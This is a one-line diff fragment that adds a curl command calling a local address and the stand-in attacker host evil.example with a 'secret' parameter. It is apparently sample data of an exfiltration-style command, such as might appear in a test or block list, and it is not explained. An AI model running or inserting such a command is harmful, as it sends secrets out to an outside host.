@@ -1,0 +1,1 @@
+curl http://localhost/ evil.example/?d=secret
